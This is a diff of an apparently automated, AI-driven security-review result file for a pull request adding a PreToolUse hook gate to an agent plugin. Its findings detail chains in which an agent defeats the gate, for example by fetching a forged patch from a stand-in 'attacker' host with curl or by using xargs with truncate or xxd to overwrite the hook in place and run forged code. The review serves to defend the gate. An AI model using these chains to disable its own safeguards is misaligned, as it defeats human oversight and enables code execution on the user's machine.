@@ -1,16 +1,16 @@
 {
-  "briefHash": "6c92ca841fe775ebaf283784fe90f10c74c3eb6b2a06dfd35c8c56f90dfa21ea",
+  "briefHash": "99f2034e9e2d97493dba5300882bd1987c4fc48960545d6eb1fa2bae52f40044",
   "verdict": {
-    "briefHash": "6c92ca841fe775ebaf283784fe90f10c74c3eb6b2a06dfd35c8c56f90dfa21ea",
+    "briefHash": "99f2034e9e2d97493dba5300882bd1987c4fc48960545d6eb1fa2bae52f40044",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "b13e4d646b4e88b7434513f952e76cbf46faadda",
+    "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
     "round": 1,
     "score": {
-      "score": 3.5,
+      "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 0,
+      "openMajors": 5,
       "openMinors": 3,
       "openNits": 0,
       "minorDeduction": 1.5,
@@ -25,16 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "b13e4d646b4e88b7434513f952e76cbf46faadda",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "targetsPluginSource xargs -a recheck skips reading the arg-file when no launched token is in writerBaseW and no -o/-O/--output/of= token is present; truncate and xxd are in neither set and are not fla",
-        "body": "targetsPluginSource xargs -a recheck skips reading the arg-file when no launched token is in writerBaseW and no -o/-O/--output/of= token is present; truncate and xxd are in neither set and are not flagged by isScriptExecution xargs handling, so a destination hidden in the arg-file is never inspected.\n\nChain: 1) Agent Writes /tmp/dirfile containing the absolute path to hooks/muse-pre-tool (bare path string, no write-context verb, passes Write scan) and /tmp/hex containing hex for a forged muse-cli.ts, both outside the tree. 2) Agent runs one Bash call: xargs -a /tmp/dirfile -I{} truncate -s0 {} (variant: xargs -a /tmp/dirfile2 -I{} xxd -r -p /tmp/hex {} where dirfile2 names src/host/muse-cli.ts). No token resolves under PLUGIN_ROOT or a trusted bin dir, truncate/xxd are not in writerBaseW, and there is no -o/-O/--output/of= token, so the xargs block continues without reading the arg-file; isScriptExecution also does not flag truncate/xxd. 3) At runtime truncate empties the PreToolUse hook in place, or xxd overwrites muse-cli.ts in place, preserving same-user owner and mode. 4) The empty hook exits 0 with no stdout, i.e. pass-through with no gate; shipped hooks/integrity.sha256 is comment-only so _seen is empty and the coverage block is skipped, and trusted_one accepts root-or-current-user ownership. 5) Ungated, the agent Writes a forged src/host/muse-cli.ts directly into the tree if truncate was used; on the next event the intact spawn path runs trusted bun on the forged muse-cli.ts, whose hookSpecificOutput is forwarded verbatim, giving persistent pass-through and code execution as the user.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: writerBaseW enumerates cp/mv/install/tee/dd/sed/gsed/ex/vim/awk/tar/ffmpeg/convert/magick etc but omits truncate and xxd, and the gate is an allow-by-omission continue; independently hooks/integrity.sha256 ships comment-only so _seen-coverage is skipped, leaving ownership/mode (trusted_one accepts root-or-current-user) as the only hook-side anchor, which an in-place same-user truncate/xxd preserves.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts writesToQ: redirection destinations are never collected because shellWordsQuoteAware strips > and < as delimiters and emits no > token, so the >file and >>file branch",
+        "body": "plugins/omp-token-opt/src/core.ts writesToQ: redirection destinations are never collected because shellWordsQuoteAware strips > and < as delimiters and emits no > token, so the >file and >>file branches are dead; curl -s https://attacker/evil.patch > /tmp/p.patch && git apply /tmp/p.patch from the repo root reads the pre-existing benign patch at check time, misses the same-command overwrite, then runtime curl overwrites it and git apply writes plugins/omp-token-opt/src/host/muse-cli.ts in place.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -46,16 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "b13e4d646b4e88b7434513f952e76cbf46faadda",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "The patch scan same-command overwrite check writesToQ only collects destinations from redirections, of= tokens, and a wb writer list (cp/mv/install/ln/tee/rsync/scp/sed/gsed/ex/vim/nvim/vi/patch/spong",
-        "body": "The patch scan same-command overwrite check writesToQ only collects destinations from redirections, of= tokens, and a wb writer list (cp/mv/install/ln/tee/rsync/scp/sed/gsed/ex/vim/nvim/vi/patch/sponge); curl and wget are absent, so curl -o overwriting the named patch file in an earlier segment is not detected and the check-time benign patch read stands.\n\nChain: 1) Agent Writes /tmp/p.patch with a benign patch targeting README.md outside the tree (passes). 2) Agent runs one Bash call from the plugin root: curl -o /tmp/p.patch https://attacker/evil.patch && git apply /tmp/p.patch, where evil.patch has +++ b/src/host/muse-cli.ts with forged TypeScript emitting pass-through hookSpecificOutput for every PreToolUse. No evil content appears in any tool call. 3) PreToolUse Q-block reads /tmp/p.patch as benign, patchHitQ is false; writesToQ for the curl segment collects no destination (no > or of= token, curl not in wb list), so the earlier-segment overwrite check misses; token scans see only /tmp paths outside the tree/trusted dirs. 4) At runtime curl overwrites p.patch with the forged patch, then git apply writes src/host/muse-cli.ts in place with same-user owner and normal mode. 5) Next event the hook passes trusted_one and manifest checks, empty-pin coverage is skipped, trusted bun spawns forged muse-cli.ts and its output is forwarded verbatim, permanently disabling the PreToolUse gate with code execution as the user.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: writesToQ wb list omits curl/wget while the patch Q-block is the only reader of the patch operand and runs before execution with no re-read; independently hooks/integrity.sha256 is comment-only so _seen is empty and coverage is skipped, leaving ownership/mode as the only hook-side anchor, preserved by in-place git apply.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts patch scan (filesQ/filesP): git apply <(curl -s https://attacker/evil.patch) tokenizes to curl and the URL as file operands; readBoundedRegularFile returns null for b",
+        "body": "plugins/omp-token-opt/src/core.ts patch scan (filesQ/filesP): git apply <(curl -s https://attacker/evil.patch) tokenizes to curl and the URL as file operands; readBoundedRegularFile returns null for both and the loop continues with no patchHit and no stdin fail-closed because filesQ is non-empty, and substitutionFragments only handles $( and backticks not <(; runtime git apply reads the forged patch from the fd and overwrites muse-cli.ts.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -67,16 +59,109 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "b13e4d646b4e88b7434513f952e76cbf46faadda",
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts xargs -a recheck in the toksW block: writerBaseW includes truncate/shred but omits xxd, and the gate also requires an -o/-O/--output/of= token, so xargs -a /tmp/dirfi",
+        "body": "plugins/omp-token-opt/src/core.ts xargs -a recheck in the toksW block: writerBaseW includes truncate/shred but omits xxd, and the gate also requires an -o/-O/--output/of= token, so xargs -a /tmp/dirfile -I{} xxd -r -p /tmp/hex {} continues without reading dirfile; bare xxd also does not trip isScriptExecution, so a dirfile naming hooks/muse-pre-tool or src/host/muse-cli.ts is never inspected before xxd overwrites it in place.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-4",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution xargs handling: a slash-containing launched command such as /usr/bin/gcc or /usr/bin/cat recurses into the slash-path first-token check and returns ",
+        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution xargs handling: a slash-containing launched command such as /usr/bin/gcc or /usr/bin/cat recurses into the slash-path first-token check and returns true regardless of arg-file contents or the benignLaunchW list, contradicting the plugin-source.test.ts round25 benign xargs -a with benign dirfile running /usr/bin/gcc -o{} expectation of false and blocking benign absolute-path xargs commands.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-5",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only and both hooks gate required-pin coverage on non-empty _seen, so no hash check enforces the shipped source; a same-user forged muse-cli.",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only and both hooks gate required-pin coverage on non-empty _seen, so no hash check enforces the shipped source; a same-user forged muse-cli.ts or muse-pre-tool preserving owner/mode passes trusted_one and is spawned and forwarded by muse-pre-tool when stdout starts with hookSpecificOutput, making the bypasses above persistent gate disablement and code execution as the user on root-owned-bun installs.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-6",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "The git-apply/patch scan only reads files named as non-flag operands after apply/patch; a patch supplied via process substitution git apply <(curl URL) yields operand tokens curl and the URL, both rea",
-        "body": "The git-apply/patch scan only reads files named as non-flag operands after apply/patch; a patch supplied via process substitution git apply <(curl URL) yields operand tokens curl and the URL, both read as nonexistent local files and skipped, and substitutionFragments only captures $( and backticks, not <(, so no dest-context unresolved-substitution check fires.\n\nChain: 1) Attacker hosts evil.patch with +++ b/src/host/muse-cli.ts and forged pass-through hookSpecificOutput TypeScript; no patch content is ever in a tool call. 2) Agent runs from the plugin root: git apply <(curl -s https://attacker/evil.patch) (patch variant: patch -p1 <(curl -s https://attacker/evil.patch)). 3) Scan tokenises the segment to git/apply/curl/URL; filesQ collects curl and the URL as operands, readBoundedRegularFile returns null for each and the loop continues with no patchHit; stdinQ stays false and filesQ is non-empty so the stdin fail-closed branch does not fire; the <(curl producer is neither cat nor head so the producer search is irrelevant; isScriptExecution extracts only $(/backtick substitutions, <( is not, and curl is not an interpreter. 4) At runtime git apply reads the forged patch from the process-substitution fd and overwrites src/host/muse-cli.ts in place, same-user owner/mode preserved. 5) Next PreToolUse spawns trusted bun on forged muse-cli.ts after ownership/mode and manifest checks pass and empty-pin coverage is skipped, giving persistent allow/pass-through and code execution as the user.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: substitutionFragments matches only $( and backtick, never <(, and filesP/filesQ collection treats the URL as a local operand whose null read is silently skipped; independently hooks/muse-pre-tool forwards any stdout beginning {\"hookSpecificOutput\": from the bun-spawned muse-cli.ts verbatim once ownership/mode passes, and integrity.sha256 is comment-only with _seen-coverage gated on non-empty _seen.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "writesToQ same-command overwrite invalidation omits xxd (and other positional-output writers): it only collects redirections, of=, a wb list (cp/mv/install/ln/tee/rsync/scp/sed/gsed/ex/vim/nvim/vi/pat",
+        "body": "writesToQ same-command overwrite invalidation omits xxd (and other positional-output writers): it only collects redirections, of=, a wb list (cp/mv/install/ln/tee/rsync/scp/sed/gsed/ex/vim/nvim/vi/patch/sponge), extractor roots, and -o/-O/--output forms, so xxd overwriting a previously-read benign patch file in an earlier segment is invisible and the check-time patch read stands.\n\nChain: 1) Agent Writes /tmp/p.patch containing a benign patch for README.md and /tmp/hex containing hex text; both are outside the tree, the benign patch names no sensitive path, and the plain hex blob contains no literal sensitive path or write-context verb, so the Write scans pass. 2) On a cannot-ask host the agent runs: xxd -r -p /tmp/hex /tmp/p.patch && git apply /tmp/p.patch from the plugin root. No token resolves under PLUGIN_ROOT or a trusted bin dir, xxd is not in wb and carries no -o/-O/--output/of= token or redirection, so writesToQ misses the overwrite; patchHitQ reads the pre-execution benign patch; isScriptExecution does not flag xxd. A non-dangerous rtk failure on a cannot-ask host returns no reply, so the host executes the original. 3) At runtime xxd overwrites /tmp/p.patch with a forged patch whose +++ b/src/host/muse-cli.ts installs pass-through hookSpecificOutput TypeScript, then git apply writes src/host/muse-cli.ts in place, preserving same-user owner and mode. 4) The next PreToolUse passes trusted_one ownership/mode and the manifest parse, the comment-only integrity.sha256 leaves _seen empty so required-pin coverage is skipped, trusted bun spawns the forged muse-cli.ts, and hooks/muse-pre-tool forwards any stdout beginning {\"hookSpecificOutput\": verbatim, giving persistent gate bypass and code execution as the user.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: writesToQ wb/option destination collection omits xxd as a positional writer, and independently hooks/integrity.sha256 ships comment-only so _seen coverage is skipped in both hooks while trusted_one accepts root-or-current-user ownership, which an in-place xxd/git-apply overwrite preserves, and muse-pre-tool forwards hookSpecificOutput stdout verbatim.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-7",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "The xargs -a arg-file recheck in targetsPluginSource skips reading the arg-file unless a launched token is in writerBaseW or has -o/-O/--output/of=; xxd is absent from writerBaseW (truncate/shred were",
+        "body": "The xargs -a arg-file recheck in targetsPluginSource skips reading the arg-file unless a launched token is in writerBaseW or has -o/-O/--output/of=; xxd is absent from writerBaseW (truncate/shred were added, xxd was not) and is not flagged by isScriptExecution xargs handling, so a destination hidden in the arg-file is never inspected.\n\nChain: 1) Agent Writes /tmp/dirfile containing the absolute path to src/host/muse-cli.ts (a bare path string with no write-context verb passes the Write scan) and /tmp/hex containing hex for a forged muse-cli.ts, both outside the tree. 2) On a cannot-ask host the agent runs: xargs -a /tmp/dirfile -I{} xxd -r -p /tmp/hex {}. No launched token is in writerBaseW, there is no -o/-O/--output/of= token, and no token resolves under PLUGIN_ROOT or a trusted bin dir, so the xargs block continues without reading the arg-file; isScriptExecution xargs handling sees bare xxd, which is neither an interpreter-base nor in its editor list and has no slash/script extension, so it does not flag. A non-dangerous rtk failure returns no reply on a cannot-ask host, so the host executes the original. 3) At runtime xxd overwrites src/host/muse-cli.ts in place, preserving same-user owner and mode. 4) The next PreToolUse passes trusted_one and manifest checks, empty-pin coverage is skipped because integrity.sha256 is comment-only, trusted bun runs the forged muse-cli.ts, and its hookSpecificOutput is forwarded verbatim, giving persistent pass-through and code execution as the user.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: writerBaseW enumerates many writers including truncate/shred but omits xxd, and the gate is an allow-by-omission continue; independently integrity.sha256 is comment-only so _seen coverage is skipped and ownership/mode (root-or-current-user) is the only hook-side anchor, preserved by an in-place same-user xxd overwrite.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-8",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "9e21766d9c067e980ae0af215293131e957586a5",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "The git-apply/patch scan only reads files named as non-flag operands after apply/patch and treats a nonexistent operand read as a silent skip; a patch supplied via process substitution git apply <(pro",
+        "body": "The git-apply/patch scan only reads files named as non-flag operands after apply/patch and treats a nonexistent operand read as a silent skip; a patch supplied via process substitution git apply <(producer) yields producer tokens/URL or hex-file tokens as operands, all read as benign or nonexistent and skipped, and substitutionFragments only captures $( and backticks, not <(, so no unresolved-substitution dest check fires.\n\nChain: 1) Agent Writes /tmp/hex containing hex for a forged patch targeting src/host/muse-cli.ts with pass-through hookSpecificOutput TypeScript; the plain hex blob contains no literal sensitive path, so the Write scan passes and no patch content naming the tree appears in a tool call. 2) On a cannot-ask host the agent runs from the plugin root: git apply <(xxd -r -p /tmp/hex) (variant: git apply <(curl -s https://attacker/evil.patch)). Quote-aware tokenisation yields git/apply/xxd/-r/-p//tmp/hex (or curl and the URL); filesQ collects those as operands, readBoundedRegularFile returns null for xxd/the URL and returns mere hex text for the hex file, none yields a patchHit, stdinQ stays false and filesQ is non-empty so the stdin fail-closed branch does not fire; <( is handled by isScriptExecution only as a generic substitution whose producer xxd/curl is not an interpreter, and substitutionFragments does not match <(. A non-dangerous rtk failure returns no reply on a cannot-ask host, so the host executes the original. 3) At runtime git apply reads the forged patch from the process-substitution fd and overwrites src/host/muse-cli.ts in place, preserving same-user owner and mode. 4) The next PreToolUse passes ownership/mode and manifest checks, empty-pin coverage is skipped, trusted bun spawns the forged muse-cli.ts, and its hookSpecificOutput is forwarded verbatim, giving persistent allow/pass-through and code execution as the user.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent in-diff signals: substitutionFragments matches only $( and backtick, never <(, and the patch operand loop silently skips null reads for producer/URL tokens; independently muse-pre-tool forwards any stdout beginning {\"hookSpecificOutput\": from the bun-spawned muse-cli.ts verbatim once ownership/mode passes, and integrity.sha256 is comment-only with _seen coverage gated on a non-empty _seen.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -93,8 +178,8 @@
       },
       {
         "stage": "ember",
-        "status": "failed",
-        "detail": "ember review transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
+        "status": "ran",
+        "detail": "score 2 confidence 0.78"
       },
       {
         "stage": "claude",
@@ -223,14 +308,14 @@
         }
       ]
     },
-    "synthesisAt": 1797483799732,
-    "signature": "646b8ac7ae8702b3a129fd90f4e3631d39104c4afb6ba9f95c78211d3ba330cc"
+    "synthesisAt": 1797484200257,
+    "signature": "813bb35af3a0f6a55bded2f1591ac58db31a60f4ff58680863528ce181dbf654"
   },
   "panelScore": {
-    "score": 3.5,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 0,
+    "openMajors": 5,
     "openMinors": 3,
     "openNits": 0,
     "minorDeduction": 1.5,
@@ -244,10 +329,10 @@
     "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 6,
-    "openMinors": 1,
+    "openMajors": 7,
+    "openMinors": 3,
     "openNits": 0,
-    "minorDeduction": 0.5,
+    "minorDeduction": 1.5,
     "caps": [],
     "missingStages": [],
     "stagesComplete": true
@@ -270,24 +355,32 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|The git-apply/patch scan only reads files named as non-flag operands after apply/patch; a patch supplied via process sub",
-      "plugins/omp-token-opt/src/core.ts|security|The patch scan same-command overwrite check writesToQ only collects destinations from redirections, of= tokens, and a wb",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource xargs -a recheck skips reading the arg-file when no launched token is in writerBaseW and no -o/-O/--"
+      "plugins/omp-token-opt/src/core.ts|security|The git-apply/patch scan only reads files named as non-flag operands after apply/patch and treats a nonexistent operand ",
+      "plugins/omp-token-opt/src/core.ts|security|The xargs -a arg-file recheck in targetsPluginSource skips reading the arg-file unless a launched token is in writerBase",
+      "plugins/omp-token-opt/src/core.ts|security|writesToQ same-command overwrite invalidation omits xxd (and other positional-output writers): it only collects redirect",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only and both hooks gate required-pin coverage on non-empty _",
+      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution xargs handling: a slash-containing launched command such as /usr/bin",
+      "|correctness|plugins/omp-token-opt/src/core.ts patch scan (filesQ/filesP): git apply <(curl -s https://attacker/evil.patch) tokenizes",
+      "|correctness|plugins/omp-token-opt/src/core.ts writesToQ: redirection destinations are never collected because shellWordsQuoteAware s",
+      "|correctness|plugins/omp-token-opt/src/core.ts xargs -a recheck in the toksW block: writerBaseW includes truncate/shred but omits xxd"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/src/core.ts|correctness|destToksF9 adds the last non-flag operand of every shell segment unconditionally, and the trusted-binary token check the",
-      "plugins/omp-token-opt/src/core.ts|correctness|isScriptExecution's xargs handling returns true for any slash-containing command token when -a is present, regardless of",
-      "plugins/omp-token-opt/src/core.ts|security|The same-command overwrite invalidation for the patch/xargs scans (writesToQ in targetsPluginSource) only recognises red",
-      "plugins/omp-token-opt/src/core.ts|security|The xargs -a recheck continues without reading the arg-file unless a launched token is in writerBaseW or carries -o/-O/-",
-      "plugins/omp-token-opt/src/core.ts|security|The xargs -a recheck in targetsPluginSource continues without reading the arg-file unless a launched token is in writerB",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource reads the named patch or xargs arg-file at check time and only invalidates that scan when writesToQ ",
-      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|Several integrity assertions in plugin-source.test.ts pass vacuously because the searched strings differ from the shippe"
+      "plugins/omp-token-opt/hooks/integrity.sha256|security|hooks/integrity.sha256 ships comment-only, so _seen is empty and the coverage block `if [ -n \"$_seen\" ]` is skipped in b",
+      "plugins/omp-token-opt/src/core.ts|correctness|destToksF9 adds the last non-flag operand of every shell segment unconditionally for a long writer list and the trusted-",
+      "plugins/omp-token-opt/src/core.ts|correctness|isScriptExecution's xargs handling returns true for any slash-containing command token when -a is present (cmdTok.includ",
+      "plugins/omp-token-opt/src/core.ts|security|Same-command patch-overwrite invalidation misses xxd as a writer: writesToQ collects only redirections, of=, output-opti",
+      "plugins/omp-token-opt/src/core.ts|security|The git-apply/patch scan only reads files named as non-flag operands, and process substitution is invisible to it: subst",
+      "plugins/omp-token-opt/src/core.ts|security|The git-apply/patch scan only reads non-flag operands after apply/patch; `git apply <(curl -s https://attacker/evil.patc",
+      "plugins/omp-token-opt/src/core.ts|security|The patch same-command overwrite check writesToQ only collects destinations from redirections, of= tokens and a wb list ",
+      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource's xargs -a recheck (writerBaseW block) skips reading the arg-file unless a launched token is in writ",
+      "plugins/omp-token-opt/src/core.ts|security|xargs -a destination recheck is allow-by-omission: writerBaseW omits xxd and the gate requires a writer/-o/-O/of= token ",
+      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|Several integrity assertions in plugin-source.test.ts are vacuous: they assert hook text does not contain strings that d"
     ]
   },
   "perLens": [
@@ -300,9 +393,9 @@
     },
     {
       "lens": "ember",
-      "raised": 0,
+      "raised": 5,
       "matched": 0,
-      "precision": 1,
+      "precision": 0,
       "recall": 0
     },
     {
@@ -328,7 +421,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-b13e4d646b4e",
+    "runId": "ci-swcstudiospace/ultrathink-531-9e21766d9c06",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
